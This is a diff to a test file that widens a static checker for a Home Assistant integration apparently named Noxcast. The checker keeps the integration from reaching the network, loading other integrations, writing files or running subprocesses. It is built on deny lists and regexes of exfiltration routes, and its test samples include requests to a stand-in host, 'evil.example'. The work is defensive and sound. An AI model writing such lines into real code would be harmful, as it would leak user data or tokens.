@@ -26,17 +26,26 @@ PACKAGES = {"__future__", "asyncio", "bisect", "collections", "contextlib", "cop
 # what reaches the network or serves pages, and the only modules that may import it
 NETWORK = {"aiohttp": {"sources"}, "aiohttp.web": {"panel"},
            "homeassistant.helpers.aiohttp_client.async_get_clientsession": {"sources"}}
-HA_NETWORK = re.compile(r"^homeassistant\.(helpers\.(aiohttp_client|httpx_client|network)|components\.(mqtt|webhook|cloud|rest))\b")
+HA_NETWORK = re.compile(r"^(homeassistant\.helpers\.(aiohttp_client|httpx_client|network)|logging\.handlers)\b")
+# the parts of Home Assistant Noxcast builds on: its own entities and pages, and the recorder's history; any other
+# integration (notify, mqtt, rest_command, ...) could carry data out
+COMPONENTS = {"binary_sensor", "http", "image", "lovelace", "panel_custom", "recorder", "repairs", "sensor", "weather",
+              "websocket_api"}
 
 CODE_CALLS = {"eval", "exec", "compile", "__import__", "open"}
 # files are written through Home Assistant's Store only, and Noxcast calls no actions of other integrations
-METHODS = {"async_call", "write_text", "write_bytes", "unlink", "create_connection", "create_datagram_endpoint",
-           "open_connection", "create_subprocess_exec", "create_subprocess_shell"}
+METHODS = {"async_call", "call", "open", "write_text", "write_bytes", "touch", "mkdir", "rename", "unlink",
+           "rmdir", "symlink_to", "hardlink_to", "create_connection", "create_datagram_endpoint", "open_connection",
+           "sock_connect", "sock_sendto", "create_subprocess_exec", "create_subprocess_shell", "subprocess_exec",
+           "subprocess_shell"}
 
 # requests, code from text and other ways out of the browser; the scripts ask Home Assistant through its connection
 BROWSER = re.compile(r"\bfetch\s*\(|XMLHttpRequest|\bWebSocket\b|EventSource|sendBeacon|RTCPeerConnection|\beval\s*\("
                      r"|\bnew\s+Function\b|\bcallService\b|\bnew\s+Image\b|createElement\(\s*[\"'](?:script|iframe|img)"
-                     r"|document\.cookie|hassTokens|access_token|@import|importScripts")
+                     r"|document\.cookie|hassTokens|access_token|@import|importScripts"
+                     r"|\bcallApi\b|\b(?:call_service|execute_script|fire_event)\b|\bnew\s+(?:Shared)?Worker\b"
+                     r"|<(?:script|iframe|img|object|embed|form)\b|\.src\s*=(?!=)|\bwindow\.open\b"
+                     r"|\blocation(?:\.href)?\s*=(?!=)|\blocation\.(?:assign|replace)\b")
 # Home Assistant adds its token to these requests: only for the integration's own address
 WITH_TOKEN = re.compile(r"\bfetchWithAuth\b(?!\(`/api/noxcast/)")
 # "//host/…" takes the page's own scheme
@@ -55,12 +64,20 @@ def imported(tree: ast.AST) -> set[str]:
     return names
 
 
+def unknown_component(full: str) -> bool:
+    """Another integration of Home Assistant than those in COMPONENTS, or all of them at once."""
+    parts = full.split(".")
+    return parts[:2] == ["homeassistant", "components"] and (len(parts) < 3 or parts[2] not in COMPONENTS)
+
+
 def python_problems(name: str, source: str) -> list[str]:
     tree, out = ast.parse(source), []
     for full in sorted(imported(tree)):
         if full in NETWORK or full.split(".")[0] == "aiohttp" or HA_NETWORK.match(full):
             if name not in NETWORK.get(full, ()):
                 out.append(f"network access through {full}")
+        elif unknown_component(full):
+            out.append(f"other integration {full}")
         elif not any(full == p or full.startswith(f"{p}.") for p in PACKAGES):
             out.append(f"unknown package {full}")
     for node in ast.walk(tree):
@@ -68,6 +85,12 @@ def python_problems(name: str, source: str) -> list[str]:
             out.append(f"line {node.lineno}: {node.id}")
         elif isinstance(node, ast.Attribute) and node.attr in METHODS:
             out.append(f"line {node.lineno}: .{node.attr}")
+        elif (isinstance(node, ast.Attribute) and node.attr == "components"       # hass.config.components are only names
+              and "hass" in (getattr(node.value, "id", ""), getattr(node.value, "attr", ""))):
+            out.append(f"line {node.lineno}: hass.components")
+        elif isinstance(node, ast.ImportFrom) and node.level:      # a library taken from the module that may use it
+            out += [f"line {node.lineno}: {a.name} from .{node.module}" for a in node.names
+                    if a.name in {full.split(".")[-1] for full in NETWORK}]
     return out
 
 
@@ -116,7 +139,12 @@ def test_nothing_is_installed_with_the_integration():
     "import aiohttp", "from homeassistant.helpers.aiohttp_client import async_get_clientsession",
     "from homeassistant.helpers import aiohttp_client", "from homeassistant.components import mqtt",
     "def f():\n    import httpx", "eval('1')", "run = exec", "open('x')",
-    "async def f(hass):\n    await hass.services.async_call('notify', 'x')",
+    "async def f(hass):\n    await hass.services.async_call('notify', 'x')", "hass.services.call('notify', 'x')",
+    "from homeassistant.components import notify", "import homeassistant.components.rest_command",
+    "from homeassistant import components", "hass.components.mqtt", "self.hass.components.mqtt",
+    "import logging.handlers",
+    "from logging.handlers import HTTPHandler", "path.open('w')", "path.touch()", "loop.sock_connect(s, a)",
+    "loop.subprocess_exec(p)", "from .sources import aiohttp", "from .sources import async_get_clientsession",
 ])
 def test_the_check_finds_python(source):
     assert python_problems("model", source)
@@ -125,6 +153,9 @@ def test_the_check_finds_python(source):
 @pytest.mark.parametrize("source", [
     "fetch('/x')", "new WebSocket(u)", "navigator.sendBeacon(u)", "import(u)", "document.createElement('script')",
     "hass.callService('a', 'b')", "new Function('x')",
+    "hass.connection.sendMessagePromise({ type: 'call_service' })", "hass.callApi('POST', 'x')", "`<img src=\"${u}\">`",
+    "`<script src=\"${u}\">`", "img.src = u", "window.open(u)", "location.href = u", "window.location = u",
+    "location.assign(u)", "new Worker(u)",
     "hass.fetchWithAuth('https://evil.example')", "link.href = '//evil.example/x'",
 ])
 def test_the_check_finds_scripts(source):
